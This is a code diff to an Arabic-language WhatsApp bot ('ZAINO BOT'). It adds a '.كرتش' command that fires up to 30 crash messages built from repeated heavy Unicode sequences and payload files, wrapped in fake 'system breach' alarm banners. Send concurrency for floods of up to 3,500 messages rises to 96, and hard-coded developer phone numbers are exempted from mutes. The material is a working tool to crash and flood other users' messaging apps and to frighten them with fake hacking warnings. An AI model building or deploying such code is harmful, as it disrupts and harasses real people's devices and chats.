@@ -16,6 +16,8 @@ const DATA_PATH = path.join(__dirname, "extraData.json");
 const CACHE_DIR = path.join(__dirname, "media_cache");
 const AUDIO_LAUGH = path.join(__dirname, "laugh.ogg");
 const CRASH_PAYLOAD_PATH = path.join(__dirname, "crash_payload.txt");
+const KARTESH_DIR = path.join(__dirname, "kartesh_folder");
+const KARTESH_PAYLOAD_PATH = path.join(__dirname, "kartesh_payload.txt");
 const MAX_MSG_CACHE = 400;
 const MAX_VIDEO_DURATION_SEC = 120;
 
@@ -23,11 +25,18 @@ const MIN_QUEUE_COUNT = 10;
 const MAX_QUEUE_COUNT = 3500;
 const MAX_TAYAR_COUNT = 3500;
 const MAX_RAKHAMA100_COUNT = 3500;
+const MIN_KARTESH_COUNT = 1;
+const MAX_KARTESH_COUNT = 30;
 
 const DEFAULT_OWNERS = String(process.env.BOT_OWNERS || "")
   .split(",")
   .map((s) => s.replace(/\D/g, ""))
   .filter(Boolean);
+
+const PROTECTED_DEV_PHONES = [
+  "201096593329",
+  "201282655010"
+];
 
 const TAYAR_BODY = [
   "𝒁𝑨𝑰𝑵𝑶      ALMAGAL     😋",
@@ -46,11 +55,19 @@ const TAYAR_BODY = [
 ].join("\n");
 
 const CRASH_INTRO = [
-  "☠️🩸 *SYSTEM INJECTION STARTED* 🩸☠️",
-  "🕷️🔪 جاري حقن موجة الكراش... 👁️",
-  "▮▮▮▮▯▯▯▯▯▯ 24% — OVERRIDING KERNEL",
-  "▮▮▮▮▮▮▮▮▯▯ 78% — FLOODING MEMORY",
-  "▮▮▮▮▮▮▮▮▮▮ 100% — LOCKDOWN READY ⚰️"
+  "⚠️⚠️📢🩸 *SYSTEM OVERRIDE // CRITICAL ALERT* 🩸📢⚠️⚠️",
+  "⛔ تم رصد اختراق للجلسة وسحب بيانات الذاكرة المؤقتة...",
+  "      𝒁𝑨𝑰𝑵𝑶      𝑩𝑶𝑻      ",
+  "▮▮▮▮▮▮▮▮▯▯ 89% — FLOODING KERNEL BUFFERS",
+  "▮▮▮▮▮▮▮▮▮▮ 100% — LOCKDOWN ACTIVE ⚠️📢🩸"
+].join("\n");
+
+const KARTESH_INTRO = [
+  "⚠️⚠️📢🩸 *TERMINAL LOCKDOWN // DO NOT IGNORE* 🩸📢⚠️⚠️",
+  "⛔ تحذير عاجل: تم فتح قناة البث المباشر على الجلسة...",
+  "      𝒁𝑨𝑰𝑵𝑶      𝑩𝑶𝑻      ",
+  "🩸 [01] ┈┈┈┈┈┈┈┈┈┈┈┈ كسر التشفير جارٍ",
+  "📢 [02] ┈┈┈┈┈┈┈┈┈┈┈┈ إسقاط الطبقات ⚠️"
 ].join("\n");
 
 const CRASH_BODY = [
@@ -61,13 +78,14 @@ const CRASH_BODY = [
 ].join("\n");
 
 const CRASH_DESTROY_INTRO = [
-  "🚨⚠️🛑🕷️ *FATAL OVERRIDE // DO NOT CLOSE* 🕷️🛑⚠️🚨",
-  "⛔👁️ تحذير أخير: تم قفل الجلسة وسحب المفاتيح 🔪🩸",
+  "⚠️⚠️📢🩸 *FATAL OVERRIDE // DO NOT CLOSE* 🩸📢⚠️⚠️",
+  "⛔ تحذير أخير: تم قفل الجلسة وسحب المفاتيح فوراً...",
+  "      𝒁𝑨𝑰𝑵𝑶      𝑩𝑶𝑻      ",
   "⬜".repeat(60),
-  "⚠️ [01] 🩸🕷️ سحب النسخة الاحتياطية والرسائل...",
-  "🛑 [34] 🕷️👁️ ضرب الذاكرة... الشاشة بتسود ⬛💀",
-  "🚨 [72] 🔪🩸 كسر التشفير... الصوت بيقطع 🔇👻",
-  "☢️ [100] ⚰️🕯️ مفيش رجوع — الموجة نازلة فوراً ☠️🦇"
+  "⚠️ [01] 🩸 سحب النسخة الاحتياطية والرسائل...",
+  "📢 [34] 🩸 ضرب الذاكرة... الشاشة بتسود ⬛",
+  "⚠️ [72] 🩸 كسر التشفير... الصوت بيقطع 🔇",
+  "🩸 [100] ⛔ مفيش رجوع — الموجة نازلة فوراً ⚠️📢"
 ].join("\n");
 
 const RAW_CRASH_UNIT =
@@ -78,8 +96,13 @@ const RAW_CRASH_UNIT =
   "㜺ཽ".repeat(256) +
   "㜸ཽ".repeat(256);
 
+const RAW_KARTESH_UNIT =
+  "৯৯৯৯৯৯৯৯৯♚" +
+  "㜸ཽ".repeat(128) +
+  "㜺ཽ".repeat(128);
+
 const KNOWN_COMMANDS = [
-  ".اوامر", ".امر", ".وقف", ".كراش تدمير", ".كراش", ".طير", ".رخامهه", ".رخامه",
+  ".اوامر", ".امر", ".وقف", ".كراش تدمير", ".كراش", ".كرتش", ".طير", ".رخامهه", ".رخامه",
   ".ستيكر", ".ستيكر صوتي", ".ازاله خلفيه", ".ايديت", ".mp3", ".شيل",
   ".سحب_صوره", ".عرض", ".استرجاع_رسائل", ".استرجاع_صوره", ".استرجاع فيديو",
   ".لصق الجروب", ".ai", ".بحث", ".زكرني", ".ترجمه", ".عكس", ".اختار",
@@ -106,19 +129,112 @@ function readCrashPayloadCached() {
   }
 }
 
+let cachedKarteshItems = null;
+let cachedKarteshSignature = "";
+
+function ensureKarteshFolder() {
+  try {
+    if (!fs.existsSync(KARTESH_DIR)) {
+      fs.mkdirSync(KARTESH_DIR, { recursive: true });
+    }
+    const defaultFile = path.join(KARTESH_DIR, "payload.txt");
+    if (!fs.existsSync(defaultFile)) {
+      const seed = fs.existsSync(KARTESH_PAYLOAD_PATH)
+        ? fs.readFileSync(KARTESH_PAYLOAD_PATH, "utf8")
+        : RAW_KARTESH_UNIT;
+      fs.writeFileSync(defaultFile, seed, "utf8");
+    }
+  } catch (err) {
+    console.error("KARTESH_DIR_ERR:", err?.message || err);
+  }
+}
+
+function sanitizeKarteshText(raw = "") {
+  return String(raw)
+    .normalize("NFC")
+    .replace(/[\u200e\u200f\u202a-\u202e\u061c]/g, "")
+    .replace(/zinks\s*bot/gi, "𝒁𝑨𝑰𝑵𝑶      𝑩𝑶𝑻")
+    .trim();
+}
+
+function readKarteshFolderCached() {
+  try {
+    ensureKarteshFolder();
+    const files = fs
+      .readdirSync(KARTESH_DIR)
+      .filter((f) => f.toLowerCase().endsWith(".txt"))
+      .sort();
+
+    const sig = files
+      .map((f) => {
+        const st = fs.statSync(path.join(KARTESH_DIR, f));
+        return `${f}:${st.mtimeMs}:${st.size}`;
+      })
+      .join("|");
+
+    if (cachedKarteshItems !== null && sig === cachedKarteshSignature) {
+      return cachedKarteshItems;
+    }
+
+    const items = [];
+    for (const f of files) {
+      const content = sanitizeKarteshText(
+        fs.readFileSync(path.join(KARTESH_DIR, f), "utf8")
+      );
+      if (content) items.push(content);
+    }
+
+    if (!items.length && fs.existsSync(KARTESH_PAYLOAD_PATH)) {
+      const fallback = sanitizeKarteshText(
+        fs.readFileSync(KARTESH_PAYLOAD_PATH, "utf8")
+      );
+      if (fallback) items.push(fallback);
+    }
+
+    cachedKarteshItems = items.length ? items : [RAW_KARTESH_UNIT];
+    cachedKarteshSignature = sig;
+    return cachedKarteshItems;
+  } catch (err) {
+    console.error("KARTESH_FOLDER_READ_ERR:", err?.message || err);
+    return [RAW_KARTESH_UNIT];
+  }
+}
+
+function getKarteshBody(index = 0) {
+  const pool = readKarteshFolderCached();
+  const core = pool[index % pool.length];
+
+  const openTop = [
+    "⚠️⚠️📢🩸 *SYSTEM BREACH // SIGNAL LOCKED* 🩸📢⚠️⚠️",
+    "⛔ تم رصد الجلسة — إغلاق التطبيق لن يوقف الدفعة",
+    "      𝒁𝑨𝑰𝑵𝑶      𝑩𝑶𝑻      ",
+    ...Array.from({ length: 2 }, (_, i) => `🩸 [${String(i + 1).padStart(2, "0")}] ┈┈┈┈┈┈┈┈┈┈┈┈`)
+  ].join("\n");
+
+  const openBottom = [
+    ...Array.from({ length: 2 }, (_, i) => `⚠️ [${String(i + 3).padStart(2, "0")}] ┈┈┈┈┈┈┈┈┈┈┈┈`),
+    "      𝒁𝑨𝑰𝑵𝑶      𝑩𝑶𝑻      ",
+    "📢🩸 انتهى التهديد المؤقت — استمرار الضخ ⚠️"
+  ].join("\n");
+
+  return `${openTop}\n\n${core}\n\n${openBottom}`;
+}
+
 function getCrashDestroyBody() {
   const rawFile = readCrashPayloadCached();
   const core = rawFile || RAW_CRASH_UNIT;
 
   const openTop = [
-    "🚨⚠️🛑🕷️ *ZAINO DESTROY WAVE* 🕷️🛑⚠️🚨",
-    "⛔👁️ ERR_SESSION_LOST // KERNEL_HALT // 0x80070005",
-    ...Array.from({ length: 4 }, (_, i) => `🩸 [${String(i + 1).padStart(2, "0")}] ┈┈┈┈┈┈┈┈┈┈┈┈`)
+    "⚠️⚠️📢🩸 *ZAINO DESTROY WAVE // KERNEL HALT* 🩸📢⚠️⚠️",
+    "⛔ ERR_SESSION_LOST // 0x80070005 // MEMORY DUMP",
+    "      𝒁𝑨𝑰𝑵𝑶      𝑩𝑶𝑻      ",
+    ...Array.from({ length: 3 }, (_, i) => `🩸 [${String(i + 1).padStart(2, "0")}] ┈┈┈┈┈┈┈┈┈┈┈┈`)
   ].join("\n");
 
   const openBottom = [
-    ...Array.from({ length: 4 }, (_, i) => `🕷️ [${String(i + 5).padStart(2, "0")}] ┈┈┈┈┈┈┈┈┈┈┈┈`),
-    "☢️ ☠️🕯️ انتهى الاتصال — لا مفر 🕯️☠️ ☢️"
+    ...Array.from({ length: 3 }, (_, i) => `⚠️ [${String(i + 4).padStart(2, "0")}] ┈┈┈┈┈┈┈┈┈┈┈┈`),
+    "      𝒁𝑨𝑰𝑵𝑶      𝑩𝑶𝑻      ",
+    "📢🩸 انتهى الاتصال — لا مفر 🩸📢⚠️"
   ].join("\n");
 
   return `${openTop}\n\n${core}\n\n${openBottom}`;
@@ -141,12 +257,69 @@ function jidUser(v) {
   return s.split("@")[0].split(":")[0];
 }
 
+function normalizePhoneEG(v = "") {
+  const digits = String(jidUser(v) || v || "").replace(/\D/g, "");
+  if (!digits) return "";
+  if (digits.startsWith("01") && digits.length === 11) return `2${digits}`;
+  return digits;
+}
+
+function extractParticipantPhones(participant) {
+  if (!participant || typeof participant !== "object") return [];
+  const candidates = [
+    participant.id,
+    participant.jid,
+    participant.lid,
+    participant.phoneNumber,
+    participant.pn
+  ];
+  return candidates.map(normalizePhoneEG).filter(Boolean);
+}
+
+function isProtectedDeveloper(v, cleanPhone = "", meta = null) {
+  const targetJid = jidStr(v);
+  const phones = new Set([normalizePhoneEG(v)]);
+
+  if (meta?.participants && targetJid) {
+    const found = meta.participants.find((p) => {
+      const ids = [p?.id, p?.jid, p?.lid].map(jidStr).filter(Boolean);
+      return ids.includes(targetJid);
+    });
+    if (found) {
+      for (const ph of extractParticipantPhones(found)) phones.add(ph);
+    }
+  }
+
+  const owners = new Set([
+    ...PROTECTED_DEV_PHONES.map(normalizePhoneEG),
+    ...DEFAULT_OWNERS.map(normalizePhoneEG)
+  ]);
+
+  for (const ph of phones) {
+    if (ph && owners.has(ph)) return true;
+  }
+
+  const botNorm = normalizePhoneEG(cleanPhone);
+  return Boolean(botNorm && phones.has(botNorm));
+}
+
+function isSelfUser(m, v, cleanPhone = "") {
+  const targetNorm = normalizePhoneEG(v);
+  const botNorm = normalizePhoneEG(cleanPhone);
+  if (targetNorm && botNorm && targetNorm === botNorm) return true;
+  if (m?.key?.fromMe) {
+    const senderNorm = normalizePhoneEG(m?.key?.participant || m?.key?.remoteJid);
+    if (!targetNorm || (senderNorm && targetNorm === senderNorm)) return true;
+  }
+  return false;
+}
+
 function isOwner(m, sender, cleanPhone) {
   if (m?.key?.fromMe) return true;
-  const senderNum = jidUser(sender).replace(/\D/g, "");
-  const botNum = String(cleanPhone || "").replace(/\D/g, "");
+  const senderNum = normalizePhoneEG(sender);
+  const botNum = normalizePhoneEG(cleanPhone);
   if (senderNum && botNum && senderNum === botNum) return true;
-  return Boolean(senderNum && DEFAULT_OWNERS.includes(senderNum));
+  return Boolean(senderNum && (DEFAULT_OWNERS.map(normalizePhoneEG).includes(senderNum) || PROTECTED_DEV_PHONES.includes(senderNum)));
 }
 
 function pick(arr) {
@@ -402,7 +575,7 @@ function isChatMissingError(err) {
 }
 
 async function waitInterruptible(jid, job, waitMs) {
-  const chunk = 15;
+  const chunk = 5;
   for (let waited = 0; waited < waitMs; waited += chunk) {
     if (job.cancelled || stopFlags.get(jid)) return false;
     await sleep(Math.min(chunk, waitMs - waited));
@@ -410,15 +583,7 @@ async function waitInterruptible(jid, job, waitMs) {
   return !(job.cancelled || stopFlags.get(jid));
 }
 
-function enqueueChat(jid, task) {
-  const prev = chatQueues.get(jid) || Promise.resolve();
-  const next = prev.then(task, task).catch(() => {});
-  chatQueues.set(jid, next);
-  return next;
-}
-
-// إطلاق صاروخي بدفعات مولّدة لحظيًا (مناسب حتى 3500 رسالة مع العداد)
-function sendRocketQueue(sock, jid, total, buildItem, quotedFirst = null, concurrency = 24, batchPauseMs = 0, label = "rocket") {
+function sendRocketQueue(sock, jid, total, buildItem, quotedFirst = null, concurrency = 96, batchPauseMs = 0, label = "rocket") {
   attachChatDeleteWatchers(sock);
   stopChatQueue(jid, "replaced");
   stopFlags.set(jid, false);
@@ -468,42 +633,6 @@ function sendRocketQueue(sock, jid, total, buildItem, quotedFirst = null, concur
 
   chatQueues.set(jid, runner.catch(() => {}));
   return runner;
-}
-
-async function sendOrderedQueue(sock, jid, items, stepMs = 50, pauseEvery = 45, pauseMs = 180, label = "queue") {
-  attachChatDeleteWatchers(sock);
-  stopChatQueue(jid, "replaced");
-  stopFlags.set(jid, false);
-
-  const job = { cancelled: false, reason: null, label, sent: 0, total: items.length };
-  activeJobs.set(jid, job);
-
-  return enqueueChat(jid, async () => {
-    try {
-      for (let i = 0; i < items.length; i++) {
-        if (job.cancelled || stopFlags.get(jid)) break;
-        const item = items[i];
-        try {
-          await sock.sendMessage(jid, item.content, item.quoted ? { quoted: item.quoted } : undefined);
-          job.sent = i + 1;
-        } catch (err) {
-          if (isChatMissingError(err)) {
-            stopChatQueue(jid, "chat_removed_or_closed");
-            break;
-          }
-          await sleep(15);
-        }
-        if (job.cancelled || stopFlags.get(jid)) break;
-        if (i < items.length - 1) {
-          const waitMs = typeof item.afterDelayMs === "number" ? item.afterDelayMs : stepMs;
-          if (waitMs > 0 && !(await waitInterruptible(jid, job, waitMs))) break;
-          if (pauseEvery > 0 && (i + 1) % pauseEvery === 0 && !(await waitInterruptible(jid, job, pauseMs))) break;
-        }
-      }
-    } finally {
-      if (activeJobs.get(jid) === job) activeJobs.delete(jid);
-    }
-  });
 }
 
 async function downloadMediaBuffer(mediaMsg, type) {
@@ -734,7 +863,7 @@ function done(jid, cmd) { console.log("EXTRA_CMD_OK:", jid, cmd); return true; }
 
 function buildAllCommandsMenu() {
   return [
-    "📜 *قائمة الأوامر الـ 87 (ZAINO BOT)* 🩸",
+    "📜 *قائمة الأوامر الـ 88 (ZAINO BOT)* 🩸",
     "━━━━━━━━━━━━━━━━━━━━",
     "",
     "📌 *القوائم والتحكم في الطوابير:*",
@@ -743,98 +872,99 @@ function buildAllCommandsMenu() {
     "3. 🛑 .وقف / وقف",
     `4. ⚠️📢⚠️🩸 .كراش تدمير <10-${MAX_QUEUE_COUNT}>`,
     `5. ⚠️📢⚠️🩸 .كراش <10-${MAX_QUEUE_COUNT}>`,
-    `6. 🦅 .طير <10-${MAX_TAYAR_COUNT}>`,
-    `7. 🪨 .رخامهه [عدد - حد أقصى ${MAX_RAKHAMA100_COUNT}]`,
-    "8. 🧱 .رخامه [عدد]",
-    "9. ⚡ .رشق / رشق",
-    "10. 🔥 .رشقق / رشقق",
+    `6. ⚡ .كرتش <${MIN_KARTESH_COUNT}-${MAX_KARTESH_COUNT}>`,
+    `7. 🦅 .طير <10-${MAX_TAYAR_COUNT}>`,
+    `8. 🪨 .رخامهه [عدد - حد أقصى ${MAX_RAKHAMA100_COUNT}]`,
+    "9. 🧱 .رخامه [عدد]",
+    "10. ⚡ .رشق / رشق",
+    "11. 🔥 .رشقق / رشقق",
     "",
     "🛡️ *إدارة الجروبات:*",
-    "11. 📣 منشن / .منشن",
-    "12. 🚪 .برا / برا",
-    "13. 🥾 .طرد / طرد",
-    "14. 🔇 .كتم / كتم",
-    "15. 🔊 .الغاء_كتم / .فك الكتم",
-    "16. ⬆️ .رول / .ترقية",
-    "17. ⬇️ .خفض / .تنزيل",
-    "18. 🔒 .قفل_الجروب / قفل الجروب",
-    "19. 🔓 .فتح_الجروب / فتح الجروب",
-    "20. ✨ .ترحيب / ترحيب",
-    "21. 👋 .وداع / وداع",
-    "22. 🧹 .زرف / زرف",
-    "23. 📋 .لصق الجروب / .لصق",
+    "12. 📣 منشن / .منشن",
+    "13. 🚪 .برا / برا",
+    "14. 🥾 .طرد / طرد",
+    "15. 🔇 .كتم / كتم",
+    "16. 🔊 .الغاء_كتم / .فك الكتم",
+    "17. ⬆️ .رول / .ترقية",
+    "18. ⬇️ .خفض / .تنزيل",
+    "19. 🔒 .قفل_الجروب / قفل الجروب",
+    "20. 🔓 .فتح_الجروب / فتح الجروب",
+    "21. ✨ .ترحيب / ترحيب",
+    "22. 👋 .وداع / وداع",
+    "23. 🧹 .زرف / زرف",
+    "24. 📋 .لصق الجروب / .لصق",
     "",
     "🎬 *الميديا والاسترجاع:*",
-    "24. 🧩 .ستيكر / ستيكر",
-    "25. 🎙️ .ستيكر صوتي / .ستيكر_صوتي",
-    "26. 🖼️ .ازاله خلفيه / .ازاله_خلفيه",
-    "27. 🎞️ .ايديت / ايديت",
-    "28. 🎵 .mp3 <لينك>",
-    "29. ✂️ .شيل / شيل",
-    "30. 📸 .سحب_صوره / .سحب صورة",
-    "31. 👁️ .عرض / عرض",
-    "32. 💬 .استرجاع_رسائل / استرجاع",
-    "33. 🗃️ .استرجاع_صوره",
-    "34. 📹 .استرجاع فيديو",
+    "25. 🧩 .ستيكر / ستيكر",
+    "26. 🎙️ .ستيكر صوتي / .ستيكر_صوتي",
+    "27. 🖼️ .ازاله خلفيه / .ازاله_خلفيه",
+    "28. 🎞️ .ايديت / ايديت",
+    "29. 🎵 .mp3 <لينك>",
+    "30. ✂️ .شيل / شيل",
+    "31. 📸 .سحب_صوره / .سحب صورة",
+    "32. 👁️ .عرض / عرض",
+    "33. 💬 .استرجاع_رسائل / استرجاع",
+    "34. 🗃️ .استرجاع_صوره",
+    "35. 📹 .استرجاع فيديو",
     "",
     "🤖 *الذكاء والأدوات والتذكيرات:*",
-    "35. 🧠 .ai <سؤال>",
-    "36. 🔎 .بحث <موضوع>",
-    "37. ⏰ .زكرني <وقت/الساعة> <رسالة>",
-    "38. 🌐 .ترجمه <نص>",
-    "39. 🔁 .عكس <نص>",
-    "40. 🎲 .اختار <خيارات>",
-    "41. 🔗 .رابط <لينك>",
-    "42. 📡 ping",
-    "43. ℹ️ معلومات",
-    "44. 🖥️ .جلسات / جلسات",
-    "45. 🕒 .وقت",
-    "46. 📅 .تاريخ",
-    "47. ⚙️ .حاله_السيرفر",
-    "48. 👑 .المطور",
-    "49. 🔔 .تذكيرات",
-    "50. 📝 .ملخص",
-    "51. 📜 .قوانين",
-    "52. 🏘️ .معلومات_الجروب",
-    "53. 🏷️ .نسخه",
+    "36. 🧠 .ai <سؤال>",
+    "37. 🔎 .بحث <موضوع>",
+    "38. ⏰ .زكرني <وقت/الساعة> <رسالة>",
+    "39. 🌐 .ترجمه <نص>",
+    "40. 🔁 .عكس <نص>",
+    "41. 🎲 .اختار <خيارات>",
+    "42. 🔗 .رابط <لينك>",
+    "43. 📡 ping",
+    "44. ℹ️ معلومات",
+    "45. 🖥️ .جلسات / جلسات",
+    "46. 🕒 .وقت",
+    "47. 📅 .تاريخ",
+    "48. ⚙️ .حاله_السيرفر",
+    "49. 👑 .المطور",
+    "50. 🔔 .تذكيرات",
+    "51. 📝 .ملخص",
+    "52. 📜 .قوانين",
+    "53. 🏘️ .معلومات_الجروب",
+    "54. 🏷️ .نسخه",
     "",
     "💰 *النقاط والاقتصاد:*",
-    "54. 🪪 .بروفايلي / .نظام",
-    "55. 🎁 .مكافاه",
-    "56. 🏦 .بنك",
-    "57. 💸 .تحويل <عدد>",
-    "58. 🏆 .توب",
-    "59. 🛡️ .درع",
-    "60. 🕵️ .سرقه",
+    "55. 🪪 .بروفايلي / .نظام",
+    "56. 🎁 .مكافاه",
+    "57. 🏦 .بنك",
+    "58. 💸 .تحويل <عدد>",
+    "59. 🏆 .توب",
+    "60. 🛡️ .درع",
+    "61. 🕵️ .سرقه",
     "",
     "🎮 *الألعاب والتسلية والردود:*",
-    "61. ❌⭕ xo + 1-9",
-    "62. 🎯 .نرد",
-    "63. 🪙 .عمله",
-    "64. 😂 .نكته",
-    "65. 💡 .انصحني",
-    "66. 🕌 .ديني",
-    "67. 👻 .رعب",
-    "68. 🤔 .لو_خيروك",
-    "69. ❓ .لعبه_اسئله",
-    "70. 😬 .فضيحه",
-    "71. 🚨 .تحقيق",
-    "72. 🔮 .تنبؤ",
-    "73. 🎂 .خمن_عمري",
-    "74. 🍀 .حظك",
-    "75. ❤️ .حب",
-    "76. 🤝 .تعاف",
-    "77. 🪵 .لوح",
-    "78. 🔊 .صوت",
-    "79. 📱 .اظهار_رقم",
-    "80. 🤪 .نسبه_غباء",
-    "81. 🧠 .نسبه_ذكاء",
-    "82. 🗣️ .نسبه_هبد",
-    "83. 🧩 .فزوره / .لغز",
-    "84. 🤲 .دعاء / .اذكار",
-    "85. 📌 .حقيقه / .صراحه / .تحدي",
-    "86. ⚖️ .مقارنه / .مزاج / .طاقه / .بطاريه / .شحن",
-    "87. 🎟️ .سؤال_عشوائي / .مين_حبيبي / .مراتي / .طلقي",
+    "62. ❌⭕ xo + 1-9",
+    "63. 🎯 .نرد",
+    "64. 🪙 .عمله",
+    "65. 😂 .نكته",
+    "66. 💡 .انصحني",
+    "67. 🕌 .ديني",
+    "68. 👻 .رعب",
+    "69. 🤔 .لو_خيروك",
+    "70. ❓ .لعبه_اسئله",
+    "71. 😬 .فضيحه",
+    "72. 🚨 .تحقيق",
+    "73. 🔮 .تنبؤ",
+    "74. 🎂 .خمن_عمري",
+    "75. 🍀 .حظك",
+    "76. ❤️ .حب",
+    "77. 🤝 .تعاف",
+    "78. 🪵 .لوح",
+    "79. 🔊 .صوت",
+    "80. 📱 .اظهار_رقم",
+    "81. 🤪 .نسبه_غباء",
+    "82. 🧠 .نسبه_ذكاء",
+    "83. 🗣️ .نسبه_هبد",
+    "84. 🧩 .فزوره / .لغز",
+    "85. 🤲 .دعاء / .اذكار",
+    "86. 📌 .حقيقه / .صراحه / .تحدي",
+    "87. ⚖️ .مقارنه / .مزاج / .طاقه / .بطاريه / .شحن",
+    "88. 🎟️ .سؤال_عشوائي / .مين_حبيبي / .مراتي / .طلقي",
     "",
     "💬 *ردود سريعة:* .نور_عيوني | .زين_بيحب_رينو | .بحبك_اوي_يرنودتي | .بحبك | .مش_بحبك | .زهقان | .مجال | .زينو | .عمك | .استفسار | .بوت",
     "━━━━━━━━━━━━━━━━━━━━"
@@ -848,47 +978,48 @@ function buildUnifiedCommandsMenu() {
     "",
     "1️⃣ *السبام والكراش:*",
     "1. `.وقف` — إيقاف فوري لأي طابور",
-    `2. ⚠️📢⚠️🩸 \`.كراش تدمير <10-${MAX_QUEUE_COUNT}>\` — موجة 500KB`,
-    `3. ⚠️📢⚠️🩸 \`.كراش <10-${MAX_QUEUE_COUNT}>\` — كراش سريع`,
-    `4. \`.طير <10-${MAX_TAYAR_COUNT}>\` — طيران مرقم`,
-    "5. `.رخامه [عدد]` — رخامة (افتراضي 20)",
-    `6. \`.رخامهه [عدد]\` — ZAINO EL MAGAL (افتراضي 100، أقصى ${MAX_RAKHAMA100_COUNT})`,
-    "7. `.رشق` / `.رشقق` — رشق تفاعلات",
+    `2. ⚠️📢⚠️🩸 \`.كراش تدمير <10-${MAX_QUEUE_COUNT}>\` — موجة 500KB صاروخ`,
+    `3. ⚠️📢⚠️🩸 \`.كراش <10-${MAX_QUEUE_COUNT}>\` — كراش صاروخ`,
+    `4. ⚠️📢⚠️🩸 \`.كرتش <${MIN_KARTESH_COUNT}-${MAX_KARTESH_COUNT}>\` — كرتش صاروخ من مجلد kartesh_folder`,
+    `5. \`.طير <10-${MAX_TAYAR_COUNT}>\` — طيران مرقم صاروخ`,
+    "6. `.رخامه [عدد]` — رخامة (افتراضي 20)",
+    `7. \`.رخامهه [عدد]\` — ZAINO EL MAGAL (افتراضي 100، أقصى ${MAX_RAKHAMA100_COUNT})`,
+    "8. `.رشق` / `.رشقق` — رشق تفاعلات",
     "",
     "2️⃣ *إدارة الجروبات:*",
-    "8. `منشن` — منشن الجميع",
-    "9. `.برا` / `.طرد` — طرد عضو",
-    "10. `.كتم` / `.الغاء_كتم` — كتم وفك كتم",
-    "11. `.رول` — ترقية مشرف",
-    "12. `.خفض` — تنزيل مشرف",
-    "13. `.قفل_الجروب` / `.فتح_الجروب` — قفل وفتح",
-    "14. `.ترحيب` / `.وداع` — ترحيب ووداع",
-    "15. `.زرف` — تفريغ الجروب",
-    "16. `.لصق` / `.لصق الجروب` — نسخ/لصق الجروب 😋",
+    "9. `منشن` — منشن الجميع",
+    "10. `.برا` / `.طرد` — طرد عضو",
+    "11. `.كتم` / `.الغاء_كتم` — كتم وفك كتم",
+    "12. `.رول` — ترقية مشرف",
+    "13. `.خفض` — تنزيل مشرف",
+    "14. `.قفل_الجروب` / `.فتح_الجروب` — قفل وفتح",
+    "15. `.ترحيب` / `.وداع` — ترحيب ووداع",
+    "16. `.زرف` — تفريغ الجروب",
+    "17. `.لصق` / `.لصق الجروب` — نسخ/لصق الجروب 😋",
     "",
     "3️⃣ *الميديا والاسترجاع (للمطورين):*",
-    "17. `.ستيكر` — ريبلاي صورة/فيديو → ملصق",
-    "18. `.ستيكر صوتي` — ريبلاي فيديو → صوت",
-    "19. `.ازاله خلفيه` — إزالة خلفية صورة",
-    "20. `.ايديت` — إيديت قوي للفيديو",
-    "21. `.mp3 <لينك>` — تحميل صوت",
-    "22. `.شيل` — إزالة علامة مائية من فيديو 😋",
-    "23. `.سحب_صوره` / `.عرض` — سحب وعرض صورة",
-    "24. `.استرجاع_رسائل` — استرجاع رسائل",
-    "25. `.استرجاع_صوره` — *(مطورين فقط)* استرجاع صورة",
-    "26. `.استرجاع فيديو` — *(مطورين فقط، أقل من دقيقتين)* استرجاع فيديو 😋",
+    "18. `.ستيكر` — ريبلاي صورة/فيديو → ملصق",
+    "19. `.ستيكر صوتي` — ريبلاي فيديو → صوت",
+    "20. `.ازاله خلفيه` — إزالة خلفية صورة",
+    "21. `.ايديت` — إيديت قوي للفيديو",
+    "22. `.mp3 <لينك>` — تحميل صوت",
+    "23. `.شيل` — إزالة علامة مائية من فيديو 😋",
+    "24. `.سحب_صوره` / `.عرض` — سحب وعرض صورة",
+    "25. `.استرجاع_رسائل` — استرجاع رسائل",
+    "26. `.استرجاع_صوره` — *(مطورين فقط)* استرجاع صورة",
+    "27. `.استرجاع فيديو` — *(مطورين فقط، أقل من دقيقتين)* استرجاع فيديو 😋",
     "",
     "4️⃣ *الذكاء والأدوات والتذكيرات:*",
-    "27. `.ai <سؤال>` — ذكاء اصطناعي",
-    "28. `.بحث <موضوع>` — بحث على الإنترنت",
-    "29. `.زكرني <وقت/الساعة> <رسالة>` — تذكير مجدول",
-    "30. `.ترجمه <نص>` — ترجمة سريعة",
-    "31. `.عكس` / `.اختار` / `.وقت` / `.تاريخ` / `ping` / `.جلسات`",
+    "28. `.ai <سؤال>` — ذكاء اصطناعي",
+    "29. `.بحث <موضوع>` — بحث على الإنترنت",
+    "30. `.زكرني <وقت/الساعة> <رسالة>` — تذكير مجدول",
+    "31. `.ترجمه <نص>` — ترجمة سريعة",
+    "32. `.عكس` / `.اختار` / `.وقت` / `.تاريخ` / `ping` / `.جلسات`",
     "",
     "5️⃣ *النقاط والألعاب والتسلية:*",
-    "32. `xo` + `1-9` — لعبة XO",
-    "33. `.بروفايلي` / `.توب` / `.تحويل` / `.بنك` / `.مكافاه` / `.درع` / `.سرقه`",
-    "34. `.نكته` / `.انصحني` / `.ديني` / `.رعب` / `.فضيحه` / `.تحقيق` / `.نسب`",
+    "33. `xo` + `1-9` — لعبة XO",
+    "34. `.بروفايلي` / `.توب` / `.تحويل` / `.بنك` / `.مكافاه` / `.درع` / `.سرقه`",
+    "35. `.نكته` / `.انصحني` / `.ديني` / `.رعب` / `.فضيحه` / `.تحقيق` / `.نسب`",
     "━━━━━━━━━━━━━━━━━━━━"
   ].join("\n");
 }
@@ -912,7 +1043,13 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
   const data = loadData();
   const mutedSet = new Set(data.muted || []);
 
-  if (isGroup && mutedSet.has(`${jid}:${sender}`) && !m.key.fromMe) {
+  if (
+    isGroup &&
+    mutedSet.has(`${jid}:${sender}`) &&
+    !m.key.fromMe &&
+    !isProtectedDeveloper(sender, cleanPhone) &&
+    !isSelfUser(m, sender, cleanPhone)
+  ) {
     sock.sendMessage(jid, { delete: m.key }).catch(() => {});
     return true;
   }
@@ -959,7 +1096,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
     return await sock.sendMessage(jid, { text: msg }, { quoted: m }), done(jid, ".وقف");
   }
 
-  // .كراش تدمير <10-3500>
+  // .كراش تدمير <10-3500> — صاروخ
   const crashDestroyMatch = raw.match(/^\.كراش\s+تدمير(?:\s+(\d+))?$/i);
   if (crashDestroyMatch) {
     const rawNum = crashDestroyMatch[1] ? Number(crashDestroyMatch[1]) : NaN;
@@ -977,14 +1114,38 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
         ? { content: { text: CRASH_DESTROY_INTRO } }
